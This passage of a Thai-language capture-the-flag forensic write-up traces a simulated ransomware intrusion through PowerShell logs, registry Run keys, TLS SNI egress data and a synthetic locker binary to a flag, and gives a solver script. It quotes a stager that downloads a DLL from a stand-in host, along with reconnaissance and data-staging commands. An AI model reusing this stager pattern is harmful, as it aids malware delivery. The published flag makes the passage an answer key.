+        print(text)</code></pre>
+<pre><code>$ErrorActionPreference = 'SilentlyContinue'
+$ua = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) cid=0rch1d'
+$mutexName = 'Global\sunr1se'
+$m = New-Object System.Threading.Mutex($false, $mutexName)
+if (-not $m.WaitOne(0, $false)) { exit }
+$stage = 'http://cdn.wowsa-cdn.example.invalid/s/a9f3'
+$dst = Join-Path $env:ProgramData 'WowzaUpdate\su.dll'
+Invoke-WebRequest -Uri $stage -OutFile $dst -UserAgent $ua -UseBasicParsing</code></pre>
+<p>ต่อมาดูคำสั่งอื่นบนเครื่องเดียวกัน (<code>FIN-PC-07</code>) เพื่อหาเวลา staging:</p>
+<pre><code>2026-10-27T02:23:00Z whoami /all
+2026-10-27T02:24:41Z whoami /all; net group "Domain Admins" /domain
+2026-10-28T06:22:41Z dir D:\Finance\ /s
+...
+2026-11-08T19:22:41Z Compress-Archive -Path D:/Finance/* -DestinationPath C:/ProgramData/WowzaUpdate/q4.dat</code></pre>
+<figure><img alt="Fragments + decoys" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/03_stager_decoded.webp"/><figcaption>Fragments + decoys</figcaption></figure>
+<h3>อ่านผลอย่างไร และเอาอะไรไปใช้ขั้นต่อไป</h3>
+<ul><li><strong>mutex = <code>sunr1se</code> คือ marker 2 (EXECUTION)</strong></li><li>stager มี <code>cid=0rch1d</code> ตรงกับขั้นที่ 1 และรันบน <strong>FIN-PC-07</strong> เวลา 2026-10-27 02:22:41 UTC (09:22 เวลาไทย, 8 นาทีหลังเมลเข้า)</li><li>drop path = <code>C:\ProgramData\WowzaUpdate\su.dll</code> ใช้เทียบกับ registry ในขั้นที่ 3</li><li><code>Compress-Archive ... q4.dat</code> เวลา <strong>2026-11-08 19:22:41 UTC</strong> (= 9 พ.ย. 02:22 +07:00) คือเวลา staging ใช้ตัดเวลาในขั้นที่ 4</li><li>4104 ไม่มีคำสั่ง <code>reg add</code> ชื่อ Run value จึงไม่อยู่ใน log ตัวนี้ ต้องหาจาก registry</li></ul>
+<h3>ทางตัน / ตัวหลอกที่มักเจอ</h3>
+<ul><li>มี script อีก 3 ตัวที่ใช้ <code>Global\&lt;ชื่อ&gt;</code> เหมือนกัน (<code>SapNightlyLock</code> บน ERP, <code>HMIPoll</code> บน HMI, <code>VeeamJobLock</code> บน BKP) รวมแล้ว 20 block ที่มี <code>Mutex</code> แต่มีตัวเดียวที่มี <code>cid=0rch1d</code> ใช้ cid เป็นตัวตัดสิน ไม่ใช่ความ "ดูร้าย" ของชื่อ</li><li>ถ้า grep ทีละ record จะเจอสคริปต์ admin ครบแต่ไม่เจอ <code>sunr1se</code> เลย จะเข้าใจผิดว่าไม่มี stager ในไฟล์</li><li>record 4104 ที่เป็น <code>$global:? ; function prompt {...}</code> เป็น noise ที่ PowerShell สร้างเอง ไม่ต้องสนใจ</li><li>เวลาใน evtx เป็น UTC (<code>Z</code>) ส่วนในเมลเป็น +07:00 ถ้าไม่แปลงจะคิดผิดเรื่องลำดับเหตุการณ์</li></ul>
+<hr/>
+<h2>ขั้นที่ 3: STAYING - หา persistence ใน registry hive</h2>
+<h3>เป้าหมายของขั้นนี้</h3>
+<p>หาชื่อ Run value ที่ผู้บุกรุกสร้างเพื่ออยู่ต่อ (marker 3) และหา IP ของเครื่องที่โดน เพื่อไปกรอง <code>egress.db</code></p>
+<h3>ทำไมต้องทำ / มองหาอะไร</h3>
+<p>ขั้นที่ 2 ให้ drop path มาแล้ว <code>ProgramData\WowzaUpdate\su.dll</code> ผู้บุกรุกที่อยากให้ DLL รันหลังรีบูตต้องสร้าง Run value ชี้ไปที่ไฟล์นั้น ดังนั้นเงื่อนไขคือ "Run value ที่ path ตรงตัวกับ drop path" ไม่ใช่ "value แปลก ๆ ใน ProgramData"</p>
+<h3>วิธีทำ</h3>
+<p>ไฟล์ <code>*_NTUSER.DAT</code> และ <code>*_SOFTWARE</code> ขึ้นต้นด้วย <code>regf</code> ตรวจก่อน:</p>
+<pre><code>file dist/*_SOFTWARE dist/*NTUSER.DAT
+xxd dist/FIN-PC-07_NTUSER.DAT | head -1</code></pre>
+<pre><code>BKP-SRV-01_SOFTWARE:   MS Windows registry file, NT/2000 or above
+ERP-APP-01_SOFTWARE:   MS Windows registry file, NT/2000 or above
+PLANT-HMI-02_SOFTWARE: MS Windows registry file, NT/2000 or above
+FIN-PC-07_NTUSER.DAT:  MS Windows registry file, NT/2000 or above
+00000000: 7265 6766 0100 0000 0100 0000 801a fe82  regf............</code></pre>
+<p>อ่านด้วย <code>python-registry</code>: ชื่อเครื่อง, IP (<code>DhcpIPAddress</code>), ค่าใน <code>Run</code> และข้อมูล <code>StartupApproved\Run</code> (12 byte: state 4 byte + FILETIME 8 byte เป็น UTC):</p>
+<pre><code>import os, struct
+from datetime import datetime, timedelta, timezone
+from Registry import Registry
+ft = lambda b: datetime(1601,1,1,tzinfo=timezone.utc) + timedelta(microseconds=struct.unpack("&lt;Q", b)[0]//10)
+for name in sorted(os.listdir("dist")):
+    if not name.endswith(("_NTUSER.DAT", "_SOFTWARE")): continue
+    h = Registry.Registry("dist/" + name)
+    host = h.open("ControlSet001\\Control\\ComputerName\\ComputerName").value("ComputerName").value()
+    ifs = h.open("ControlSet001\\Services\\Tcpip\\Parameters\\Interfaces")
+    print("###", name, host, [k.value("DhcpIPAddress").value() for k in ifs.subkeys()])
+    cv = h.open("Software\\Microsoft\\Windows\\CurrentVersion")
+    sa = {v.name(): v.value() for v in cv.subkey("Explorer").subkey("StartupApproved").subkey("Run").values()}
+    for v in cv.subkey("Run").values():
+        b = sa.get(v.name())
+        print(f"  {v.name():18} {v.value()[:58]!r}  changed {ft(b[4:12]):%Y-%m-%d %H:%M} UTC")</code></pre>
+<h3>ผลลัพธ์</h3>
+<pre><code>### BKP-SRV-01_SOFTWARE BKP-SRV-01 ['10.20.9.5']
+  VeeamHelper        'C:\\ProgramData\\VeeamHelper\\vh.exe'                  changed 2026-11-01 18:10 UTC
+  BackupAgent        '"C:\\Program Files\\Veeam\\agent.exe"'                 changed 2026-02-19 18:00 UTC
+### ERP-APP-01_SOFTWARE ERP-APP-01 ['10.20.6.18']
+  SapPatchAgent      '"D:\\SAP\\patch\\agent.exe" /svc'                      changed 2026-10-30 07:40 UTC
+  SapLogShip         'C:\\ProgramData\\SAPLogs\\ship.exe'                    changed 2026-11-03 03:00 UTC
+  VMware User Process '"C:\\Program Files\\VMware\\VMware Tools\\vmtoolsd.exe" -n vmu' changed 2025-11-02 02:00 UTC
+### FIN-PC-07_NTUSER.DAT FIN-PC-07 ['10.20.4.37']
+  OneDrive           '"C:\\Users\\cfo.assistant\\AppData\\Local\\Microsoft\\OneD'  changed 2026-03-14 03:00 UTC
+  Teams              '"C:\\Users\\cfo.assistant\\AppData\\Local\\Microsoft\\Team'  changed 2026-10-28 01:12 UTC
+  t4ng0Helper        'rundll32.exe C:\\ProgramData\\WowzaUpdate\\su.dll,Start'     changed 2026-10-27 02:30 UTC
+  WowzaUpdateCheck   'C:\\ProgramData\\WowzaUpdates\\check.exe'                    changed 2026-10-29 02:05 UTC
+### PLANT-HMI-02_SOFTWARE PLANT-HMI-02 ['10.20.7.9']
+  HMIWatchdog        'C:\\ProgramData\\HMI\\watchdog.exe'                    changed 2025-06-18 09:20 UTC
+  WowzaUpdate        '"C:\\Program Files\\Nimbus IT\\agent.exe"'             changed 2026-01-09 04:00 UTC</code></pre>
+<figure><img alt="Run keys" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/04_registry_runkeys.webp"/><figcaption>Run keys</figcaption></figure>
+<h3>อ่านผลอย่างไร และเอาอะไรไปใช้ขั้นต่อไป</h3>
+<ul><li><strong><code>t4ng0Helper</code> คือ marker 3 (STAYING)</strong> เพราะเป็นตัวเดียวที่ชี้ <code>C:\ProgramData\WowzaUpdate\su.dll</code> ตรงกับที่ stager เขียน และอยู่บน FIN-PC-07 ซึ่งเป็นเครื่องเดียวกับที่รัน stager</li><li>เวลาเขียนค่า 2026-10-27 02:30 UTC คือ 8 นาทีหลัง stager รัน (02:22) สอดคล้องกัน</li><li><strong>IP ของ FIN-PC-07 = <code>10.20.4.37</code></strong> ใช้เป็น <code>src</code> ในขั้นที่ 4</li></ul>
+<h3>ทางตัน / ตัวหลอกที่มักเจอ</h3>
+<ul><li><code>WowzaUpdateCheck</code> ชี้ <code>WowzaUpdates\check.exe</code> (มี <strong>s</strong>) ชื่อคล้ายและอยู่เครื่องเดียวกัน แต่ path ไม่ตรงกับ stager</li><li><code>VeeamHelper</code> (BKP) และ <code>SapLogShip</code> (ERP) ก็อยู่ใน <code>ProgramData</code> และถูกเขียน <strong>หลัง</strong> phish เหมือนกัน แต่เป็นคนละโฟลเดอร์และอยู่คนละเครื่อง</li><li><code>WowzaUpdate</code> บน PLANT-HMI-02 ชื่อตรงกับโฟลเดอร์ แต่ชี้ <code>Program Files\Nimbus IT</code> และเขียนตั้งแต่ปี 2026-01 เป็น agent ของผู้ให้บริการ IT</li><li><code>HMIWatchdog</code> เก่าตั้งแต่ปี 2025 ไม่เกี่ยวกับช่วงเวลาที่เกิดเหตุ</li><li>กฎที่ไว้แยก: <strong>path ตรงกับที่ dropper เขียน</strong> บวกเวลาเขียนอยู่หลัง stager ไม่ใช่แค่ดูชื่อหรือที่ตั้ง</li></ul>
+<hr/>
+<h2>ขั้นที่ 4: LEAVING - หาปลายทาง exfiltration ใน egress.db</h2>
+<h3>เป้าหมายของขั้นนี้</h3>
+<p>หา SNI ปลายทางที่ใช้ขโมยข้อมูล และเก็บ label หน้า SNI เป็น marker 4</p>
+<h3>ทำไมต้องทำ / มองหาอะไร</h3>
+<p>ขั้นที่ 3 ให้ IP <code>10.20.4.37</code> ขั้นที่ 2 ให้เวลา staging ข้อมูลที่ถูกบีบอัดแล้วต้องถูกส่งออกหลังจากนั้น ดังนั้นปลายทางที่หาคือ "ปลายทางที่เครื่องนี้ติดต่อ <strong>ครั้งแรก</strong> หลังเวลา staging และส่งไบต์ออกเยอะ" ตารางไม่มีคอลัมน์ชื่อโดเมน ต้อง parse SNI จาก TLS ClientHello เอง</p>
+<h3>วิธีทำ</h3>
+<p>ดู schema และสรุปราย host:</p>
+<pre><code>sqlite3 dist/egress.db ".schema" \
+  "select src,count(*),round(sum(bytes_out)/1e9,2) as gb from flows group by src order by gb desc limit 4"</code></pre>
+<pre><code>CREATE TABLE flows (ts INTEGER, src TEXT, dst_port INTEGER, proto TEXT, bytes_out INTEGER, bytes_in INTEGER, client_hello BLOB);
+10.20.9.5|16|734.0
+10.20.4.37|725|162.38
+10.20.6.18|43|3.0
+10.20.7.9|42|0.0</code></pre>
+<p><code>ts</code> เป็น epoch (UTC) ดู flow ที่ส่งออกมากที่สุดของ <code>10.20.4.37</code> และ hex ของ ClientHello:</p>
+<pre><code>sqlite3 dist/egress.db "select datetime(ts,'unixepoch'),bytes_out,hex(substr(client_hello,1,24)) from flows where src='10.20.4.37' order by bytes_out desc limit 1"</code></pre>
+<pre><code>2026-11-08 16:30:00|55000000000|16030100A00100009C03035AEB4D8C5A1A82005F015284DE</code></pre>
+<p><code>16 03 01</code> = TLS handshake record, <code>01</code> = ClientHello ต้องเดินผ่าน header, version, random 32 byte, session id, cipher suites, compression แล้ววน extension หา type <code>0x0000</code> (server_name) ตำแหน่งไม่คงที่:</p>
+<figure><img alt="ClientHello กับตำแหน่ง SNI" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/10_clienthello_sni.webp"/><figcaption>ClientHello กับตำแหน่ง SNI</figcaption></figure>
+<pre><code>def sni_of(rec):
+    p = 5 + 4 + 2 + 32                      # record hdr + handshake hdr + version + random
+    p += 1 + rec[p]                         # session id
+    p += 2 + struct.unpack("&gt;H", rec[p:p+2])[0]   # cipher suites
+    p += 1 + rec[p]                         # compression methods
+    end = p + 2 + struct.unpack("&gt;H", rec[p:p+2])[0]; p += 2   # extensions
+    while p &lt; end:
+        t, l = struct.unpack("&gt;HH", rec[p:p+4])
+        if t == 0:                          # server_name
+            return rec[p+9:p+4+l].decode()
+        p += 4 + l</code></pre>
+<p>จากนั้นรวมยอดต่อ SNI พร้อมเวลาที่เห็นครั้งแรก/ครั้งสุดท้าย เทียบกับเวลา staging <code>2026-11-08 19:22:41 UTC</code> (epoch 1794165761):</p>
+<h3>ผลลัพธ์</h3>
+<pre><code>SNI                                  flows      GB  first seen (UTC)  last seen   first&gt;staging
+onedrive-sync.example                    5  112.00  10-28 13:05       11-08 16:30 False
+v3lvet.filedrop-eu.example               6   47.38  11-08 20:12       11-08 20:47 True
+sap-export.example                       1    3.00  11-08 06:00       11-08 06:00 False
+static.wowsa-cdn.example               666    0.00  10-27 02:25       11-09 22:55 False
+line.me                                  6    0.00  10-26 05:41       11-06 12:36 False
+update.microsoft.com                     5    0.00  10-28 11:41       11-06 09:52 False
+...</code></pre>
+<p>flow ของ <code>v3lvet.filedrop-eu.example</code> 6 ก้อนวันที่ 8 พ.ย. 20:12-20:47 UTC (= 9 พ.ย. 03:12-03:47 +07:00) ก้อนละประมาณ 7.7-8.0 GB อยู่หลัง staging 50 นาที และก่อน ransom 06:02 ของวันที่ 10</p>
+<figure><img alt="Egress analysis" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/05_egress.webp"/><figcaption>Egress analysis</figcaption></figure>
+<h3>อ่านผลอย่างไร และเอาอะไรไปใช้ขั้นต่อไป</h3>
+<ul><li><strong>label หน้า SNI = <code>v3lvet</code> คือ marker 4 (LEAVING)</strong> จาก <code>v3lvet.filedrop-eu.example</code></li><li>รวม 47.38 GB สอดคล้องกับข้อมูลโฟลเดอร์ Finance ที่ถูกบีบอัดเป็น <code>q4.dat</code> ตาม "We also hold a copy of your Finance share" ใน note</li></ul>
+<h3>ทางตัน / ตัวหลอกที่มักเจอ</h3>
+<ul><li><strong>ใหญ่สุดไม่ใช่ตัวจริง</strong>: <code>onedrive-sync.example</code> 112 GB สูงกว่าเยอะ แต่เครื่องนี้เห็นมันตั้งแต่ 28 ต.ค. (ก่อน staging) และ flow สุดท้ายอยู่ก่อน staging 3 ชั่วโมง เป็น sync ปกติ ถ้าเอายอดไบต์อย่างเดียวจะได้ label <code>onedrive-sync</code> และ flag ที่ถอดได้จะเสียครึ่งหลัง (ดูตัวอย่างในขั้นที่ 6)</li><li><strong>host ที่ใหญ่สุดไม่ใช่เครื่องที่โดน</strong>: <code>10.20.9.5</code> (BKP-SRV-01) ส่ง 734 GB เพราะ backup ทุกคืน (flow ละ 44-46 GB ที่ 19:10-19:17 UTC) ไม่เกี่ยวกับ intrusion</li><li><code>sap-export.example</code> 3 GB (11-08 06:00) อยู่ก่อน staging และเป็นงาน SAP ปกติ</li><li><code>static.wowsa-cdn.example</code> 666 flow แต่ 0 GB เป็น beacon ทุก 30 นาที เห็นครั้งแรก 10-27 02:25 UTC หลัง stager 3 นาที (โดเมนเลียนแบบเดียวกับ phishing) เป็นหลักฐานเสริมว่า FIN-PC-07 ติด แต่ไม่ใช่ปลายทาง exfil</li><li>เวลาใน db เป็น epoch UTC ต้องแปลงให้เป็นเขตเวลาเดียวกับเวลา staging ก่อนเทียบ ไม่เช่นนั้น <code>first&gt;staging</code> ผิดทั้งชุด</li><li>ไม่มีคอลัมน์ SNI ใน db จึงใช้ <code>sqlite3</code> + <code>strings</code> อย่างเดียวไม่ได้ครบ (SNI อยู่ในรูป ASCII ใน blob อาจ grep เจอด้วย <code>strings</code> แต่ไม่รู้ว่าเป็น flow ไหนและตัวไหนเป็น SNI จริง ต้อง parse)</li></ul>
+<hr/>
+<h2>ขั้นที่ 5: locker.bin - reverse key schedule</h2>
+<h3>เป้าหมายของขั้นนี้</h3>
+<p>ดูว่า <code>locker.bin</code> เอา 4 marker ไปต่อกัน/ผสมอย่างไรเพื่อสร้าง key และ XOR กับข้อมูลที่ seal ไว้ (Victim-ID)</p>
+<h3>ทำไมต้องทำ / มองหาอะไร</h3>
+<p><code>ransom_note.txt</code> มีแค่ <code>Victim-ID: &lt;base64&gt;</code> ไม่มีวิธีถอด และบอกว่า "A copy of our tool is attached ... It carries no keys." ต้องหาลำดับและสูตรจากตัวโปรแกรม ไม่ต้องรัน (และรันก็ไม่ได้ผล เพราะ marker ใน binary เป็น placeholder)</p>
+<h3>วิธีทำ</h3>
+<p>ดูชนิดไฟล์และสตริงที่เกี่ยวข้อง:</p>
+<pre><code>file dist/locker.bin
+strings -a -n 6 dist/locker.bin | grep -E "WZLK|CAMPAIGN|MUTEX|RUN_VALUE|EXFIL|synthetic"</code></pre>
+<pre><code>dist/locker.bin: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), statically linked, for GNU/Linux 3.2.0, stripped
+@@This is a synthetic CTF sample. Nothing was encrypted.
+WZLK~SEALED~~v01
+WZLK~MARKERS~v01CAMPAIGN_ID
+MUTEX_NAME
+RUN_VALUE
+EXFIL_SNI_LBL</code></pre>
+<p>มี blob สองก้อนใน <code>.data</code>: <code>WZLK~SEALED~~v01</code> ตามด้วยข้อมูล 64 byte และ <code>WZLK~MARKERS~v01</code> ตามด้วย 4 slot x 16 byte (ค่าใน binary เป็นแค่ชื่อ slot: arrival, execution, staying, leaving) เทียบข้อมูล 64 byte นั้นกับ Victim-ID ใน note:</p>
+<pre><code>import base64, re
+vid = base64.b64decode(re.search(r"Victim-ID: (\S+)", open("dist/ransom_note.txt").read()).group(1))
+print(len(vid), open("dist/locker.bin", "rb").read().find(vid) &gt; 0)</code></pre>
+<pre><code>64 True</code></pre>
+<p>Victim-ID คือ blob <code>SEALED</code> ใน binary นั่นเอง ดู <code>.data</code> ที่ file offset <code>0xa3120</code>:</p>
+<pre><code>xxd -s 0xa3120 -l 128 dist/locker.bin</code></pre>
+<pre><code>000a3120: 575a 4c4b 7e53 4541 4c45 447e 7e76 3031  WZLK~SEALED~~v01
+000a3130: 1402 bf23 0420 9beb da5b 7b9d 32b9 6ce0  ...#. ...[{.2.l.
+...
+000a3180: 575a 4c4b 7e4d 4152 4b45 5253 7e76 3031  WZLK~MARKERS~v01
+000a3190: 4341 4d50 4149 474e 5f49 4400 0000 0000  CAMPAIGN_ID.....</code></pre>
+<figure><img alt="Markers ใน .data" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/09_locker_markers.webp"/><figcaption>Markers ใน .data</figcaption></figure>
+<p>จากนั้นหาโค้ดที่อ้างถึง VA ของ blob (sealed data อยู่ที่ <code>0x4a4130</code>, slot แรกของ markers อยู่ที่ <code>0x4a4190</code>) ใน disassembly:</p>
+<pre><code>objdump -d --no-show-raw-insn dist/locker.bin | grep -nE "4a4130|4a4180|4a4190"</code></pre>
+<pre><code>434:  40163d:       leaq    0x4a4180(%r12), %r14
+491:  40174d:       xorb    0x4a4130(%rcx), %al
+553:  401868:       movl    $0x4a4190, %ebx</code></pre>
+<p>ฟังก์ชันที่ 0x4015c0 คือตัวที่ทำงานจริง (ใน Ghidra/IDA จะเห็นเป็นโค้ด C สั้น ๆ):</p>
+<figure><img alt="ชิ้นส่วน disassembly ของ key schedule" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/11_locker_disasm.webp"/><figcaption>ชิ้นส่วน disassembly ของ key schedule</figcaption></figure>
+<p>ตีความ assembly:</p>
+<ol><li>ตาราง 4 ตัวบน stack ถูกตั้งเป็น <code>2, 0, 3, 1</code> (<code>movq $0x2,(%rsp)</code> และ <code>0x100000003</code> ที่ <code>8(%rsp)</code>) คือลำดับ slot ที่เอามาต่อกัน</li><li><code>r12 = (idx+1)*16</code> แล้ว <code>leaq 0x4a4180(%r12)</code> ชี้ไปที่ slot นั้นของ markers แล้วคัดลอกความยาวจริง (<code>strnlen</code> ตัวสูงสุด 15)</li><li>ลูป key: <code>rolb %cl,%al</code> โดย <code>cl = i % 5</code> (การหาร 5 ทำด้วยคูณ <code>0xCCCCCCCCCCCCCCCD</code>) แล้ว <code>xor</code> กับค่าคงที่เริ่มที่ <code>0x37</code> และเพิ่มทีละ 7</li><li>ลูปสุดท้าย <code>out[j] = sealed[j] ^ key[j % key_len]</code> สำหรับ j = 0..63 แล้วเขียนออก stdout</li></ol>
+<p>เทียบเป็นโค้ด C:</p>
+<pre><code>raw = M[2] + M[0] + M[3] + M[1];            // staying + arrival + leaving + execution
+for (i = 0; i &lt; len(raw); i++)
+    key[i] = rol8(raw[i], i % 5) ^ ((0x37 + 7*i) &amp; 0xFF);
+out[j] = sealed[j] ^ key[j % len(raw)];      // j = 0..63</code></pre>
+<h3>ผลลัพธ์</h3>
+<p>ลำดับ slot = 2, 0, 3, 1 ซึ่งตรงกับ staying, arrival, leaving, execution:</p>
+<pre><code>M[0] arrival   = 0rch1d       (ขั้นที่ 1)
+M[1] execution = sunr1se      (ขั้นที่ 2)
+M[2] staying   = t4ng0Helper  (ขั้นที่ 3)
+M[3] leaving   = v3lvet       (ขั้นที่ 4)
+raw = t4ng0Helper0rch1dv3lvetsunr1se     (30 ตัวอักษร)</code></pre>
+<h3>อ่านผลอย่างไร และเอาอะไรไปใช้ขั้นต่อไป</h3>
+<p>ได้สูตรครบแล้ว นำ marker ทั้ง 4 ที่เก็บมาใส่ตามลำดับ 2,0,3,1 แล้วถอดใน ขั้นที่ 6</p>
+<h3>ทางตัน / ตัวหลอกที่มักเจอ</h3>
+<ul><li><strong><code>key_old</code></strong>: ใน binary ยังมีอีกสูตรคือต่อ marker ตามลำดับ 0,1,2,3 แล้ว xor <code>(0x11 + 3i)</code> ไม่มี rotate อยู่หลัง <code>cmpl $0x7777</code> ที่ตัวแปร <code>not_available_flag</code> ไม่เคยเป็น <code>0x7777</code> (branch ตาย) ถ้าเลือกสูตรนี้จะได้ข้อมูลขยะ</li><li>ใน <code>.rodata</code> มีสตริงสไตล์ ransomware (<code>.wowza_locked</code>, <code>Send 0.5 BTC ...</code>, <code>README_RESTORE_FILES.txt</code>) ที่ไม่ถูกเรียกใช้ ไม่ต้องไปตามหา C2 หรือ wallet</li><li>placeholder <code>CAMPAIGN_ID</code>, <code>MUTEX_NAME</code>, <code>RUN_VALUE</code>, <code>EXFIL_SNI_LBL</code> เป็นแค่ชื่อ slot ไม่ใช่คำตอบ และไม่ต้องรัน binary (จะได้ผลเป็นขยะเพราะ marker ยังเป็น placeholder)</li><li>ถ้าลืมว่า key ถูกต่อ "ก่อน rotate" แล้วเอา marker มา rotate แยกทีละอัน ผลจะผิด ต้อง rotate ด้วย index <code>i</code> ของ key ทั้งสาย</li></ul>
+<hr/>
+<h2>ขั้นที่ 6: ถอด Victim-ID เป็น flag</h2>
+<h3>เป้าหมายของขั้นนี้</h3>
+<p>ประกอบ key จาก 4 marker แล้วถอด Victim-ID</p>
+<h3>ทำไมต้องทำ / มองหาอะไร</h3>
+<p>ครบทั้ง marker 4 ตัวและสูตรแล้ว เหลือประกอบและตรวจว่าผลลัพธ์ขึ้นต้นด้วย <code>WTCTT2026{</code></p>
+<h3>วิธีทำ</h3>
+<pre><code>import base64, re
+M = ["0rch1d", "sunr1se", "t4ng0Helper", "v3lvet"]     # arrival, execution, staying, leaving
+raw = (M[2] + M[0] + M[3] + M[1]).encode()               # t4ng0Helper0rch1dv3lvetsunr1se
+rol = lambda v, n: ((v &lt;&lt; (n &amp; 7)) | (v &gt;&gt; (8 - (n &amp; 7)))) &amp; 0xFF if n &amp; 7 else v
+key = bytes(rol(c, i % 5) ^ ((0x37 + 7*i) &amp; 0xFF) for i, c in enumerate(raw))
+vid = base64.b64decode(re.search(r"Victim-ID: (\S+)", open("dist/ransom_note.txt").read()).group(1))
+print("key:", key.hex())
+print(bytes(c ^ key[i % len(key)] for i, c in enumerate(vid)).rstrip(b"\0").decode())</code></pre>
+<h3>ผลลัพธ์</h3>
+<pre><code>key: 4356fc775012abd9ec200fe442891f916f772c7ab5000043888809306054
+WTCTT2026{typ0squ4t_m4cr0_b34c0n_p3rs1st_3xf1l_ch41n_s0lv3d}</code></pre>
+<figure><img alt="Key assembly" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/07_key_assembly.webp"/><figcaption>Key assembly</figcaption></figure>
+<figure><img alt="Solver run" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/08_flag.webp"/><figcaption>Solver run</figcaption></figure>
+<h3>อ่านผลอย่างไร</h3>
+<p>ข้อความอ่านออกเป็นภาษา leet (typosquat, macro, beacon, persist, exfil, chain solved) ซึ่งสรุปห่วงโซ่เหตุการณ์ทั้งหมดพอดี เป็นสัญญาณว่าถูกต้อง</p>
+<h3>ทางตัน / ตัวหลอกที่มักเจอ: ผิด marker ตัวเดียวก็เห็น</h3>
+<p>ผลลัพธ์จริงเมื่อผิดทีละจุด (รันจริง) ช่วยบอกว่าผิดที่ไหน เพราะ key เป็นแบบวนซ้ำ ตัวอักษรที่ถอดออกมาถูกจะอยู่เป็นช่วง ๆ:</p>
+<pre><code>ถูกต้อง                         : WTCTT2026{typ0squ4t_m4cr0_b34c0n_p3rs1st_3xf1l_ch41n_s0lv3d}
+ใช้ SNI label onedrive-sync     : WTCTT2026{typ0squP\x9e\xcf\x7f...        (ผิดที่ตำแหน่ง leaving)
+ใช้ mutex SapNightlyLock        : WTCTT2026{typ0squ4t_m4csqA\x1aR...       (ผิดที่ตำแหน่ง execution)
+ใช้ Run value WowzaUpdateCheck  : t\xe2'\xbcA/\x1a...                       (ผิดตั้งแต่ตัวแรก)
+ลำดับ 0,1,2,3 (ไม่สลับ)           : \x13\xd8w,D\x1e...                       (ขยะทั้งสาย)
+key_old (ลำดับ/สูตรเก่า)          : 5d\xcbQ(d\xcb...                         (ขยะทั้งสาย)</code></pre>
+<p>ถ้าได้ข้อความที่ขึ้นต้นถูกแล้วค่อย ๆ เพี้ยน ให้ดูว่า marker ตัวไหนอยู่ตรงตำแหน่งนั้นของ <code>raw</code></p>
+<hr/>
+<h2>Solver script ฉบับเต็ม</h2>
+<p>ต้องมี <code>oletools</code>, <code>python-registry</code>, <code>python-evtx</code> (ติดตั้งใน virtualenv แยก) วางไฟล์โจทย์ไว้ในโฟลเดอร์ <code>dist</code> แล้วรัน:</p>
+<pre><code>python3 -m venv venv &amp;&amp; ./venv/bin/pip install oletools python-registry python-evtx
+./venv/bin/python solve.py dist</code></pre>
+<p>หมายเหตุ: ห้าม <code>pip install evtx</code> (ตัว Rust) ลง environment เดียวกับ <code>python-evtx</code> เพราะชื่อแพ็กเกจ <code>Evtx</code> ชนกันบนระบบไฟล์ที่ไม่สนตัวพิมพ์</p>
+<pre><code>#!/usr/bin/env python3
+"""Reference solver for Wowza Lockdown. Reads only the player artifacts.
+needs: oletools, python-registry, python-evtx (e.g. a venv with `pip install oletools python-registry python-evtx`).
+usage: python3 solve.py [dist_dir]"""
+import base64
+import glob
+import io
+import mailbox
+import re
+import sqlite3
+import struct
+import sys
+import xml.etree.ElementTree as ET
+from collections import defaultdict
+from datetime import datetime, timedelta, timezone
+
+from Evtx.Evtx import Evtx
+from oletools.olevba import VBA_Parser
+from Registry import Registry
+
+D = sys.argv[1] if len(sys.argv) &gt; 1 else "dist"
+NS = {"e": "http://schemas.microsoft.com/win/2004/08/events/event"}
+
+
+def lev(a, b):
+    prev = list(range(len(b) + 1))
+    for i, ca in enumerate(a, 1):
+        cur = [i]
+        for j, cb in enumerate(b, 1):
+            cur.append(min(prev[j] + 1, cur[-1] + 1, prev[j - 1] + (ca != cb)))
+        prev = cur
+    return prev[-1]
+
+
+# 1. ARRIVAL - typosquatted sender, SPF fail, attachment -&gt; VBA macro (olevba)
+print("== 1. email_headers.mbox + attachment ==")
+victim_domain = "wowza.co.th"
+phish = None
+for m in mailbox.mbox(f"{D}/email_headers.mbox"):
+    dom = re.search(r"@([\w.\-]+)&gt;?", m["From"]).group(1)
+    auth = m["Authentication-Results"] or ""
+    d = lev(dom, victim_domain)
+    print(f"  {dom:28} lev={d} spf_fail={'spf=fail' in auth}  subj={m['Subject'][:40]!r}")
+    if 0 &lt; d &lt;= 2 and "spf=fail" in auth:
+        phish = m
+print("  -&gt; phishing mail:", phish["From"], "| to:", phish["To"])
+att = next(p for p in phish.walk() if p.get_filename())
+vp = VBA_Parser(att.get_filename(), data=att.get_payload(decode=True))
+src = "\n".join(code for _, _, _, code in vp.extract_macros())
+shift = int(re.search(r"Chr\(v - (\d+)\)", src).group(1))
+dec = lambda arr: "".join(chr(int(x) - shift) for x in arr.split(","))
+campaign = dec(re.search(r"campaignId = Dec\(Array\(([\d,]+)\)\)", src).group(1))
+print(f"  -&gt; {att.get_filename()}: campaignId (shift {shift}) = {campaign}")
+
+# 2. EXECUTION - 4104 fragments reassembled by ScriptBlockId; only the stager carrying our cid
+print("\n== 2. PowerShell-Operational.evtx ==")
+blocks = defaultdict(dict)
+meta = {}
+events = []
+with Evtx(f"{D}/PowerShell-Operational.evtx") as log:
+    for rec in log.records():
+        x = ET.fromstring(rec.xml())
+        eid = x.find("e:System/e:EventID", NS).text
+        comp = x.find("e:System/e:Computer", NS).text
+        ts = datetime.fromisoformat(x.find("e:System/e:TimeCreated", NS).get("SystemTime").replace("Z", "+00:00"))
+        dd = {d.get("Name"): d.text or "" for d in x.findall("e:EventData/e:Data", NS)}
+        events.append((ts, comp, dd["ScriptBlockText"]))
+        blocks[dd["ScriptBlockId"]][int(dd["MessageNumber"])] = dd["ScriptBlockText"]
+        meta[dd["ScriptBlockId"]] = (comp, ts, int(dd["MessageTotal"]))
+print(f"  {len(events)} script-block records, {len(blocks)} distinct blocks")
+stager = None
+for sid, parts in blocks.items():
+    text = "".join(parts[i] for i in sorted(parts))
+    if "Mutex" in text:
+        mu = re.search(r"mutexName\s*=\s*'Global\\([^']+)'", text).group(1)
+        real = f"cid={campaign}" in text
